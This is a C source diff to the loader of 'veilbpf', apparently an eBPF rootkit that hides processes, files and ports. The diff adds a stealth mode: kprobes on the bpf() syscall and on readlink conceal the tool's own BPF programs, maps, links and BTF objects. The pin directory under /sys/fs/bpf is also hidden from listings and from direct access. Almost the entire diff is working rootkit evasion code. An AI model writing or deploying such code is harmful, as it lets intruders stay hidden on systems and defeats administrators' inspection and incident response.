@@ -51,13 +51,19 @@ struct veilbpf_loader {
 	int gd_extra, rd_extra;
 	struct bpf_program *p_lsm[2];
 	struct bpf_link *l_lsm[2];
+	struct bpf_program *p_bpf[2];
+	struct bpf_link *l_bpf[2];
+	struct bpf_program *p_rl[4];
+	struct bpf_link *l_rl[4];
 
 	int stats_fd, lsm_stats_fd;
 	int hidden_pids_fd, names_fd, ports_fd, ports_bin_fd, cfg_fd;
-	int lsm_hidden_pids_fd, lsm_names_fd, lsm_cfg_fd;
+	int hid_ids_fd, main_pinpath_fd;
+	int lsm_hidden_pids_fd, lsm_names_fd, lsm_cfg_fd, lsm_pinpath_fd;
 
 	int variant, hash_bytes;
-	bool lsm_loaded, pin, net_attached, verbose;
+	bool lsm_loaded, pin, net_attached, verbose, stealth;
+	unsigned long long stealth_name_hash;
 	char pin_dir[PATH_MAX];
 
 	unsigned int pids[MAX_RESOLVED];
@@ -88,6 +94,9 @@ static const char *pin_names[] = {
 	"kprobe_recvfrom", "kretprobe_recvfrom",
 	"kprobe_recvmsg", "kretprobe_recvmsg",
 	"lsm_file_open", "lsm_inode_getattr",
+	"kprobe_bpf", "kretprobe_bpf",
+	"kprobe_readlink", "kretprobe_readlink",
+	"kprobe_readlinkat", "kretprobe_readlinkat",
 	/* progs map keeps the tail-call loop programs (and their maps) alive
 	 * after the daemon dies; without this the kernel clears a prog_array
 	 * when its last user-space reference goes away */
@@ -319,6 +328,156 @@ static void detach_net(struct veilbpf_loader *ld)
 	ld->net_attached = false;
 }
 
+/* ---- kernel-level stealth: hide our own BPF object IDs ------------------ */
+
+#define HID_ID_PROG 1
+#define HID_ID_MAP  2
+#define HID_ID_LINK 3
+#define HID_ID_BTF  4
+
+struct lsm_pin_path_u {
+	char s[64];
+};
+
+static void hid_add_id(struct veilbpf_loader *ld, unsigned int type,
+		       unsigned int id)
+{
+	__u64 key;
+	__u8 one = 1;
+
+	if (ld->hid_ids_fd < 0 || !id)
+		return;
+	key = ((__u64)type << 32) | id;
+	bpf_map_update_elem(ld->hid_ids_fd, &key, &one, BPF_ANY);
+}
+
+static void collect_obj_ids(struct veilbpf_loader *ld, struct bpf_object *obj)
+{
+	struct bpf_program *p;
+	struct bpf_map *m;
+
+	if (!obj || ld->hid_ids_fd < 0)
+		return;
+	bpf_object__for_each_program(p, obj) {
+		struct bpf_prog_info info;
+		__u32 len = sizeof(info);
+		int fd = bpf_program__fd(p);
+
+		if (fd < 0)
+			continue;
+		memset(&info, 0, sizeof(info));
+		if (bpf_obj_get_info_by_fd(fd, &info, &len) == 0) {
+			hid_add_id(ld, HID_ID_PROG, info.id);
+			if (info.btf_id > 1)
+				hid_add_id(ld, HID_ID_BTF, info.btf_id);
+		}
+	}
+	bpf_object__for_each_map(m, obj) {
+		struct bpf_map_info info;
+		__u32 len = sizeof(info);
+		int fd = bpf_map__fd(m);
+
+		if (fd < 0)
+			continue;
+		memset(&info, 0, sizeof(info));
+		if (bpf_obj_get_info_by_fd(fd, &info, &len) == 0) {
+			hid_add_id(ld, HID_ID_MAP, info.id);
+			if (info.btf_id > 1)
+				hid_add_id(ld, HID_ID_BTF, info.btf_id);
+		}
+	}
+}
+
+static void collect_link_id(struct veilbpf_loader *ld, struct bpf_link *link)
+{
+	struct bpf_link_info info;
+	__u32 len = sizeof(info);
+	int fd;
+
+	if (!link || ld->hid_ids_fd < 0)
+		return;
+	fd = bpf_link__fd(link);
+	if (fd < 0)
+		return;
+	memset(&info, 0, sizeof(info));
+	if (bpf_obj_get_info_by_fd(fd, &info, &len) == 0)
+		hid_add_id(ld, HID_ID_LINK, info.id);
+}
+
+static void refresh_hidden_ids(struct veilbpf_loader *ld)
+{
+	if (!ld->stealth || ld->hid_ids_fd < 0)
+		return;
+	collect_obj_ids(ld, ld->obj);
+	collect_obj_ids(ld, ld->lsm_obj);
+	for (int i = 0; i < 2; i++) {
+		collect_link_id(ld, ld->l_gd[i]);
+		collect_link_id(ld, ld->l_rd[i]);
+		collect_link_id(ld, ld->l_rf[i]);
+		collect_link_id(ld, ld->l_rm[i]);
+		collect_link_id(ld, ld->l_lsm[i]);
+		collect_link_id(ld, ld->l_bpf[i]);
+	}
+	for (int i = 0; i < VEILBPF_GD_EXTRA_MAX; i++)
+		collect_link_id(ld, ld->l_gd_extra[i]);
+	for (int i = 0; i < VEILBPF_RD_EXTRA_MAX; i++)
+		collect_link_id(ld, ld->l_rd_extra[i]);
+	for (int i = 0; i < 4; i++)
+		collect_link_id(ld, ld->l_rl[i]);
+}
+
+static void update_pinpath_map(int fd, const char *dir)
+{
+	struct lsm_pin_path_u pp;
+	__u32 k = 0;
+
+	if (fd < 0)
+		return;
+	memset(&pp, 0, sizeof(pp));
+	if (dir && *dir)
+		snprintf(pp.s, sizeof(pp.s), "%s", dir);
+	bpf_map_update_elem(fd, &k, &pp, BPF_ANY);
+}
+
+static void update_lsm_pinpath(struct veilbpf_loader *ld, const char *dir)
+{
+	update_pinpath_map(ld->lsm_pinpath_fd, dir);
+}
+
+static void attach_stealth_hooks(struct veilbpf_loader *ld)
+{
+	if (!ld->stealth)
+		return;
+	if (!ld->p_bpf[0] || !ld->p_bpf[1]) {
+		if (ld->verbose)
+			fprintf(stderr, "veilbpf: stealth BPF programs missing; stealth disabled\n");
+		ld->stealth = false;
+		return;
+	}
+	/* record ids of already-loaded object programs/maps/btf before the
+	 * bpf syscall filter becomes visible */
+	collect_obj_ids(ld, ld->obj);
+	collect_obj_ids(ld, ld->lsm_obj);
+	update_pinpath_map(ld->main_pinpath_fd, ld->pin_dir);
+
+	ld->l_bpf[0] = attach_one(ld, ld->p_bpf[0], "kprobe_bpf", false);
+	ld->l_bpf[1] = attach_one(ld, ld->p_bpf[1], "kretprobe_bpf", false);
+	if (!ld->l_bpf[0] || !ld->l_bpf[1]) {
+		if (ld->verbose)
+			fprintf(stderr, "veilbpf: stealth bpf() filter attach failed%s\n",
+				errno == EPERM ? " (kprobes blocked?)" : "");
+	}
+	static const char *const rl_pins[4] = {
+		"kprobe_readlink", "kretprobe_readlink",
+		"kprobe_readlinkat", "kretprobe_readlinkat",
+	};
+	for (int i = 0; i < 4; i++) {
+		if (ld->p_rl[i])
+			ld->l_rl[i] = attach_one(ld, ld->p_rl[i], rl_pins[i], false);
+	}
+	refresh_hidden_ids(ld);
+}
+
 static void update_pid_map(int fd, unsigned int pid, bool add)
 {
 	__u8 one = 1;
@@ -368,6 +527,8 @@ static int load_main_object(struct veilbpf_loader *ld, const unsigned char *blob
 	ld->ports_fd = map_fd(ld->obj, "ports");
 	ld->ports_bin_fd = map_fd(ld->obj, "ports_bin");
 	ld->cfg_fd = map_fd(ld->obj, "cfg");
+	ld->hid_ids_fd = map_fd(ld->obj, "hid_ids");
+	ld->main_pinpath_fd = map_fd(ld->obj, "pinpath");
 	if (ld->stats_fd < 0 || ld->hidden_pids_fd < 0 || ld->names_fd < 0 ||
 	    ld->ports_fd < 0 || ld->ports_bin_fd < 0 || ld->cfg_fd < 0) {
 		fprintf(stderr, "veilbpf: missing maps in BPF object\n");
@@ -419,6 +580,12 @@ static int load_main_object(struct veilbpf_loader *ld, const unsigned char *blob
 	ld->p_rf[1] = bpf_object__find_program_by_name(ld->obj, "kr_recvfrom");
 	ld->p_rm[0] = bpf_object__find_program_by_name(ld->obj, "kp_recvmsg");
 	ld->p_rm[1] = bpf_object__find_program_by_name(ld->obj, "kr_recvmsg");
+	ld->p_bpf[0] = bpf_object__find_program_by_name(ld->obj, "kp_bpf");
+	ld->p_bpf[1] = bpf_object__find_program_by_name(ld->obj, "kr_bpf");
+	ld->p_rl[0] = bpf_object__find_program_by_name(ld->obj, "kp_readlink");
+	ld->p_rl[1] = bpf_object__find_program_by_name(ld->obj, "kr_readlink");
+	ld->p_rl[2] = bpf_object__find_program_by_name(ld->obj, "kp_readlinkat");
+	ld->p_rl[3] = bpf_object__find_program_by_name(ld->obj, "kr_readlinkat");
 	if (!ld->p_gd[0] || !ld->p_gd[1]) {
 		fprintf(stderr, "veilbpf: getdents hook programs missing\n");
 		err = -ENOENT;
@@ -432,7 +599,7 @@ fail:
 		ld->obj = NULL;
 	}
 	ld->stats_fd = ld->hidden_pids_fd = ld->names_fd = -1;
-	ld->ports_fd = ld->ports_bin_fd = ld->cfg_fd = -1;
+	ld->ports_fd = ld->ports_bin_fd = ld->cfg_fd = ld->hid_ids_fd = ld->main_pinpath_fd = -1;
 	return err;
 }
 
@@ -492,8 +659,11 @@ struct veilbpf_loader *loader_create(const struct veilbpf_config *cfg,
 	ld->verbose = verbose;
 	ld->stats_fd = ld->lsm_stats_fd = -1;
 	ld->hidden_pids_fd = ld->names_fd = ld->ports_fd = ld->ports_bin_fd = ld->cfg_fd = -1;
-	ld->lsm_hidden_pids_fd = ld->lsm_names_fd = ld->lsm_cfg_fd = -1;
+	ld->hid_ids_fd = -1;
+	ld->main_pinpath_fd = -1;
+	ld->lsm_hidden_pids_fd = ld->lsm_names_fd = ld->lsm_cfg_fd = ld->lsm_pinpath_fd = -1;
 	ld->pin = cfg->pin;
+	ld->stealth = cfg->stealth != 0;
 	snprintf(ld->pin_dir, sizeof(ld->pin_dir), "%s", cfg->pin_dir);
 
 	if (kernel_version(&maj, &min, &pat) != 0) {
@@ -628,6 +798,7 @@ struct veilbpf_loader *loader_create(const struct veilbpf_config *cfg,
 			ld->lsm_names_fd = map_fd(ld->lsm_obj, "names");
 			ld->lsm_cfg_fd = map_fd(ld->lsm_obj, "cfg");
 			ld->lsm_stats_fd = map_fd(ld->lsm_obj, "stats");
+			ld->lsm_pinpath_fd = map_fd(ld->lsm_obj, "pinpath");
 			ld->p_lsm[0] = bpf_object__find_program_by_name(ld->lsm_obj, "hide_file_open");
 			ld->p_lsm[1] = bpf_object__find_program_by_name(ld->lsm_obj, "hide_inode_getattr");
 			if (ld->lsm_cfg_fd >= 0) {
@@ -636,6 +807,8 @@ struct veilbpf_loader *loader_create(const struct veilbpf_config *cfg,
 
 				bpf_map_update_elem(ld->lsm_cfg_fd, &k, &v, BPF_ANY);
 			}
+			if (ld->lsm_pinpath_fd >= 0)
+				update_lsm_pinpath(ld, ld->stealth ? ld->pin_dir : NULL);
 			ld->l_lsm[0] = attach_one(ld, ld->p_lsm[0], "lsm_file_open", true);
 			ld->l_lsm[1] = attach_one(ld, ld->p_lsm[1], "lsm_inode_getattr", true);
 			ld->lsm_loaded = ld->l_lsm[0] || ld->l_lsm[1];
@@ -647,9 +820,12 @@ struct veilbpf_loader *loader_create(const struct veilbpf_config *cfg,
 			"direct /proc/<pid> and hidden file paths stay accessible\n");
 	}
 
+	attach_stealth_hooks(ld);
+
 	/* initial config application */
 	if (loader_apply_config(ld, cfg) != 0)
 		goto fail;
+	refresh_hidden_ids(ld);
 	if (cfg->npids > 0) {
 		unsigned int tmp[MAX_RESOLVED];
 		int n = 0;
@@ -694,6 +870,17 @@ void loader_destroy(struct veilbpf_loader *ld)
 	}
 	detach_one(ld, &ld->l_gd[0], "kprobe_getdents64");
 	detach_one(ld, &ld->l_gd[1], "kretprobe_getdents64");
+	{
+		static const char *const rl_pins[4] = {
+			"kprobe_readlink", "kretprobe_readlink",
+			"kprobe_readlinkat", "kretprobe_readlinkat",
+		};
+
+		for (int i = 0; i < 4; i++)
+			detach_one(ld, &ld->l_rl[i], rl_pins[i]);
+		detach_one(ld, &ld->l_bpf[0], "kprobe_bpf");
+		detach_one(ld, &ld->l_bpf[1], "kretprobe_bpf");
+	}
 	detach_one(ld, &ld->l_lsm[0], "lsm_file_open");
 	detach_one(ld, &ld->l_lsm[1], "lsm_inode_getattr");
 	if (ld->pin)
@@ -784,6 +971,35 @@ int loader_apply_config(struct veilbpf_loader *ld,
 	memcpy(ld->name_hashes, nh, sizeof(unsigned long long) * nn);
 	ld->nnames = nn;
 
+	/* stealth: hide the pin directory entry itself from getdents listings
+	 * of /sys/fs/bpf (direct path access is hidden by the LSM pinpath map).
+	 * Only the main names map is updated; the LSM names map must keep
+	 * allowing the on-disk binary if it happens to be named like the dir. */
+	{
+		unsigned long long want = 0;
+
+		if (ld->stealth) {
+			const char *base = strrchr(ld->pin_dir, '/');
+
+			base = base ? base + 1 : ld->pin_dir;
+			want = hash_name(base, ld->hash_bytes);
+		}
+		if (ld->stealth_name_hash && ld->stealth_name_hash != want) {
+			int user_has = 0;
+
+			for (int j = 0; j < nn; j++)
+				if (nh[j] == ld->stealth_name_hash)
+					user_has = 1;
+			if (!user_has && ld->stealth_name_hash != want)
+				update_key_map(ld->names_fd, ld->stealth_name_hash, false);
+			ld->stealth_name_hash = 0;
+		}
+		if (want && want != ld->stealth_name_hash) {
+			update_key_map(ld->names_fd, want, true);
+			ld->stealth_name_hash = want;
+		}
+	}
+
 	/* ports */
 	for (int i = 0; i < cfg->nports && np < MAX_PORTS; i++)
 		port_keys(cfg->ports[i], &pk[np], &pb[np]), np++;
@@ -828,6 +1044,7 @@ int loader_apply_config(struct veilbpf_loader *ld,
 	} else if (np == 0 && ld->net_attached) {
 		detach_net(ld);
 	}
+	refresh_hidden_ids(ld);
 	return 0;
 }
 
@@ -876,4 +1093,9 @@ const char *loader_variant(const struct veilbpf_loader *ld)
 	default:
 		return "compat";
 	}
+}
+
+bool loader_stealth_active(const struct veilbpf_loader *ld)
+{
+	return ld && ld->stealth;
 }
